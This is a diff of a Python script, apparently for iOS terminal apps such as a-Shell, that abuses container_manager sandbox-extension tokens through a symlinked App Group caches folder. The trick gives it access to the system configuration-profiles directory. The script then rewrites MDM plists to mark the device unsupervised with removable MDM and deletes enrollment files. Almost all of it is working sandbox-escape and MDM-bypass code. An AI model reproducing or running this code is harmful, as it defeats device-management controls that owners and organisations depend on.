@@ -1,10 +1,16 @@
 #!/usr/bin/env python3
 # -*- coding: utf-8 -*-
-# wqfiles_port.py — mô phỏng MDMCleanerManager (Swift) trên a-Shell
-import os, sys, ctypes, shutil, stat, plistlib, argparse
+# wqfiles_port.py — auto detect AppGroup + MDM cleaner (Swift-style)
+import os, sys, ctypes, shutil, plistlib, argparse
 
-GROUP_ID_DEFAULT = "group.AsheKube.a-Shell"
 FLAGS = [("std", 0x0000008000000000), ("legacy", 0x0000008100000000)]
+
+DEFAULT_GROUPS = [
+    "group.AsheKube.a-Shell",
+    "group.com.daothao.wrs2026",
+    "group.libterm",
+    "group.libtermbin",
+]
 
 BASE_MDM_PATH = (
     "/private/var/containers/Shared/SystemGroup/"
@@ -16,7 +22,6 @@ TRY_PATHS = [
     "/private/var/containers/Shared/SystemGroup/systemgroup.com.apple.configurationprofiles",
 ]
 
-# Đúng danh sách Swift filesToDeleteSet (top-level only)
 FILES_TO_DELETE = {
     "ClientTruth.plist",
     "ProfileTruth.plist",
@@ -49,7 +54,7 @@ KEYS_TO_SET = {
     "AutoAdvanceSetup": True,
     "AllowPairing": True,
     "IsSupervised": False,
-    "IsMDMUnremovable": 0,  # Swift ghi 0 (integer)
+    "IsMDMUnremovable": 0,
     "IsMandatory": False,
     "IsMultiUser": False,
     "IsReturnToService": False,
@@ -60,14 +65,14 @@ KEYS_TO_SET = {
 _cm = _xpc = _sb = _libc = None
 _APPGROUP = None
 _CACHES = None
-_GROUP_ID = GROUP_ID_DEFAULT
+_GROUP_ID = None
 
 
 def p(*a):
     print(*a, flush=True)
 
 
-def _load():
+def _load_cm():
     global _cm, _xpc, _sb, _libc
     if _cm is not None:
         return
@@ -108,6 +113,57 @@ def _load():
     _libc.free.argtypes = [ctypes.c_void_p]
 
 
+def detect_appgroups():
+    """Tự đọc entitlement com.apple.security.application-groups của app hiện tại."""
+    groups = []
+    try:
+        CF = ctypes.CDLL("/System/Library/Frameworks/CoreFoundation.framework/CoreFoundation")
+        SEC = ctypes.CDLL("/System/Library/Frameworks/Security.framework/Security")
+
+        CF.CFStringCreateWithCString.argtypes = [ctypes.c_void_p, ctypes.c_char_p, ctypes.c_uint32]
+        CF.CFStringCreateWithCString.restype = ctypes.c_void_p
+        CF.CFStringGetCString.argtypes = [ctypes.c_void_p, ctypes.c_char_p, ctypes.c_long, ctypes.c_uint32]
+        CF.CFStringGetCString.restype = ctypes.c_bool
+        CF.CFArrayGetCount.argtypes = [ctypes.c_void_p]
+        CF.CFArrayGetCount.restype = ctypes.c_long
+        CF.CFArrayGetValueAtIndex.argtypes = [ctypes.c_void_p, ctypes.c_long]
+        CF.CFArrayGetValueAtIndex.restype = ctypes.c_void_p
+        CF.CFGetTypeID.argtypes = [ctypes.c_void_p]
+        CF.CFGetTypeID.restype = ctypes.c_ulong
+        CF.CFArrayGetTypeID.restype = ctypes.c_ulong
+        CF.CFRelease.argtypes = [ctypes.c_void_p]
+
+        SEC.SecTaskCreateFromSelf.argtypes = [ctypes.c_void_p]
+        SEC.SecTaskCreateFromSelf.restype = ctypes.c_void_p
+        SEC.SecTaskCopyValueForEntitlement.argtypes = [
+            ctypes.c_void_p, ctypes.c_void_p, ctypes.c_void_p
+        ]
+        SEC.SecTaskCopyValueForEntitlement.restype = ctypes.c_void_p
+
+        UTF8 = 0x08000100
+        task = SEC.SecTaskCreateFromSelf(None)
+        if not task:
+            return groups
+
+        key = CF.CFStringCreateWithCString(None, b"com.apple.security.application-groups", UTF8)
+        val = SEC.SecTaskCopyValueForEntitlement(task, key, None)
+        if val and CF.CFGetTypeID(val) == CF.CFArrayGetTypeID():
+            n = CF.CFArrayGetCount(val)
+            buf = ctypes.create_string_buffer(1024)
+            for i in range(n):
+                item = CF.CFArrayGetValueAtIndex(val, i)
+                if CF.CFStringGetCString(item, buf, 1024, UTF8):
+                    g = buf.value.decode("utf-8", "replace")
+                    if g:
+                        groups.append(g)
+            CF.CFRelease(val)
+        CF.CFRelease(key)
+        CF.CFRelease(task)
+    except Exception as e:
+        p(f"[!] detect_appgroups lỗi: {e}")
+    return groups
+
+
 def _copy_tok(r):
     ptr = _cm.container_copy_sandbox_token(r)
     if not ptr:
@@ -130,16 +186,14 @@ def _copy_path(r):
         _libc.free(ptr)
 
 
-def resolve_appname():
-    global _APPGROUP, _CACHES
-    if _APPGROUP is not None:
-        return _APPGROUP
-    _load()
+def resolve_group_container(gid):
+    """Trả về path container của AppGroup gid, hoặc None."""
+    _load_cm()
     for fl in (0x0000008000000000, 0x0000008100000000, 0):
         q = _cm.container_query_create()
         if not q:
             continue
-        ident = _xpc.xpc_string_create(_GROUP_ID.encode())
+        ident = _xpc.xpc_string_create(gid.encode())
         if not ident:
             _cm.container_query_free(q)
             continue
@@ -155,49 +209,53 @@ def resolve_appname():
                     path = pth.decode()
                     if path.startswith("/var/"):
                         path = "/private" + path
-                    _APPGROUP = path
-                    _CACHES = f"{_APPGROUP}/Library/Caches"
-                    return _APPGROUP
+                    return path
         finally:
             _cm.container_query_free(q)
     return None
 
 
-def _cleanup():
-    if not _CACHES:
-        return
+def _cleanup_caches(caches):
     try:
-        if os.path.islink(_CACHES) or os.path.isfile(_CACHES):
-            os.unlink(_CACHES)
-        elif os.path.isdir(_CACHES):
-            shutil.rmtree(_CACHES)
+        if os.path.islink(caches) or os.path.isfile(caches):
+            os.unlink(caches)
+        elif os.path.isdir(caches):
+            shutil.rmtree(caches)
+        os.makedirs(caches, exist_ok=True)
     except OSError:
         pass
 
 
-def grant(path):
-    if resolve_appname() is None:
+def grant_with_group(path, gid):
+    """Thử grant path với một AppGroup gid."""
+    global _APPGROUP, _CACHES, _GROUP_ID
+    _load_cm()
+    appgroup = resolve_group_container(gid)
+    if not appgroup:
         return None
-    _load()
+    caches = f"{appgroup}/Library/Caches"
     path = os.path.abspath(path)
     if path.startswith("/var/"):
         path = "/private" + path
+
     for _name, fl in FLAGS:
         try:
-            _cleanup()
-            os.makedirs(os.path.dirname(_CACHES), exist_ok=True)
-            os.symlink(path, _CACHES)
+            _cleanup_caches(caches)
+            os.unlink(caches) if os.path.islink(caches) or os.path.isfile(caches) else None
+            if os.path.isdir(caches):
+                shutil.rmtree(caches)
+            os.symlink(path, caches)
         except OSError:
             continue
 
         q = _cm.container_query_create()
         if not q:
-            _cleanup()
+            _cleanup_caches(caches)
             continue
-        ident = _xpc.xpc_string_create(_GROUP_ID.encode())
+        ident = _xpc.xpc_string_create(gid.encode())
         if not ident:
             _cm.container_query_free(q)
-            _cleanup()
+            _cleanup_caches(caches)
             continue
         try:
             _cm.container_query_set_class(q, 7)
@@ -216,13 +274,30 @@ def grant(path):
             try:
                 fd = os.open(path, os.O_RDONLY)
                 os.close(fd)
+                _APPGROUP = appgroup
+                _CACHES = caches
+                _GROUP_ID = gid
                 return h
             except OSError:
                 _sb.sandbox_extension_release(h)
                 continue
         finally:
             _cm.container_query_free(q)
-            _cleanup()
+            _cleanup_caches(caches)
+    return None
+
+
+def grant(path, candidates):
+    order = []
+    if _GROUP_ID:
+        order.append(_GROUP_ID)
+    for g in candidates:
+        if g not in order:
+            order.append(g)
+    for gid in order:
+        h = grant_with_group(path, gid)
+        if h is not None:
+            return h
     return None
 
 
@@ -231,40 +306,33 @@ def release(h):
         _sb.sandbox_extension_release(h)
 
 
-def grant_first_available():
+def grant_first_available(candidates):
     for path in TRY_PATHS:
-        h = grant(path)
+        h = grant(path, candidates)
         if h is not None:
             return h, path
     return None, None
 
 
-def modify_plist(path, dry_run=False):
+def modify_plist(path, candidates, dry_run=False):
     parent = os.path.dirname(path)
-    h = grant(parent)
+    h = grant(parent, candidates)
     if h is None:
         p(f"[!] modify: không grant được {parent}")
         return False
     try:
         if not os.path.exists(path):
-            p(f"[=] modify: không tồn tại {path} (bỏ qua)")
+            p(f"[=] modify: không tồn tại {path}")
             return False
         with open(path, "rb") as f:
             data = f.read()
-        try:
-            plist = plistlib.loads(data)
-        except Exception as e:
-            p(f"[!] parse lỗi {path}: {e}")
-            return False
+        plist = plistlib.loads(data)
         if not isinstance(plist, dict):
             p(f"[!] plist không phải dict: {path}")
             return False
 
-        before = sorted(plist.keys())
-        removed = []
+        removed = [k for k in KEYS_TO_REMOVE if k in plist]
         for k in KEYS_TO_REMOVE:
-            if k in plist:
-                removed.append(k)
             plist.pop(k, None)
         for k, v in KEYS_TO_SET.items():
             plist[k] = v
@@ -297,18 +365,13 @@ def modify_plist(path, dry_run=False):
         release(h)
 
 
-def remove_junk_and_stubs(mdm_url, dry_run=False):
-    h = grant(mdm_url)
+def remove_junk_and_stubs(mdm_url, candidates, dry_run=False):
+    h = grant(mdm_url, candidates)
     if h is None:
         p(f"[!] không grant được {mdm_url}")
         return
     try:
-        try:
-            items = sorted(os.listdir(mdm_url))
-        except OSError as e:
-            p(f"[!] listdir lỗi: {e}")
-            return
-
+        items = sorted(os.listdir(mdm_url))
         deleted, kept = [], []
         for name in items:
             fp = os.path.join(mdm_url, name)
@@ -332,46 +395,48 @@ def remove_junk_and_stubs(mdm_url, dry_run=False):
             else:
                 kept.append(name)
                 p(f"[=] Giữ nguyên: {name}")
-
         p(f"\nTổng kết xóa: deleted={len(deleted)}, kept={len(kept)}")
     finally:
         release(h)
 
 
 def main():
-    global _GROUP_ID
     ap = argparse.ArgumentParser(prog="wqfiles_port.py")
-    ap.add_argument("--group-id", default=GROUP_ID_DEFAULT,
-                    help="App Group ID (mặc định group.AsheKube.a-Shell)")
-    ap.add_argument("--dry-run", action="store_true",
-                    help="chỉ xem kế hoạch/không ghi, không xóa")
-    ap.add_argument("--apply", action="store_true",
-                    help="thực hiện sửa và xóa thật")
+    ap.add_argument("--group-id", action="append", default=[],
+                    help="AppGroup ưu tiên (lặp được)")
+    ap.add_argument("--dry-run", action="store_true")
+    ap.add_argument("--apply", action="store_true")
     args = ap.parse_args()
-    _GROUP_ID = args.group_id
 
-    p("=== wqfiles_port.py (Swift-style MDM cleaner) ===")
-    p(f"group-id: {_GROUP_ID}")
-    p(f"AppGroup: {resolve_appname()}")
-    p(f"base path: {BASE_MDM_PATH}")
+    detected = detect_appgroups()
+    p("=== wqfiles_port.py (auto AppGroup) ===")
+    p(f"detected groups: {detected}")
 
-    h, base = grant_first_available()
+    candidates = []
+    for g in args.group_id + detected + DEFAULT_GROUPS:
+        if g and g not in candidates:
+            candidates.append(g)
+    p(f"group candidates: {candidates}")
+
+    h, base = grant_first_available(candidates)
     if h is None or base is None:
-        p("[FAIL] Không grant được sandbox cho các path MDM.")
+        p("[FAIL] Không grant được sandbox cho bất kỳ group nào.")
         sys.exit(1)
-    p(f"[+] Grant OK: {base}")
+    p(f"[+] Grant OK: group={_GROUP_ID} appgroup={_APPGROUP} base={base}")
     release(h)
 
     dry = args.dry_run or not args.apply
 
     p(f"\n[STEP 1] CloudConfigurationDetails.plist {'(DRY)' if dry else ''}")
-    modify_plist(os.path.join(BASE_MDM_PATH, "CloudConfigurationDetails.plist"), dry_run=dry)
+    modify_plist(os.path.join(BASE_MDM_PATH, "CloudConfigurationDetails.plist"),
+                 candidates, dry_run=dry)
 
     p(f"\n[STEP 2] CloudConfigurationSetAsideDetails.plist {'(DRY)' if dry else ''}")
-    modify_plist(os.path.join(BASE_MDM_PATH, "CloudConfigurationSetAsideDetails.plist"), dry_run=dry)
+    modify_plist(os.path.join(BASE_MDM_PATH, "CloudConfigurationSetAsideDetails.plist"),
+                 candidates, dry_run=dry)
 
     p(f"\n[STEP 3] Xóa junk/stubs top-level {'(DRY)' if dry else ''}")
-    remove_junk_and_stubs(BASE_MDM_PATH, dry_run=dry)
+    remove_junk_and_stubs(BASE_MDM_PATH, candidates, dry_run=dry)
 
     if dry:
         p("\n[*] Chưa ghi/xóa gì. Chạy lại với --apply để thực hiện.")
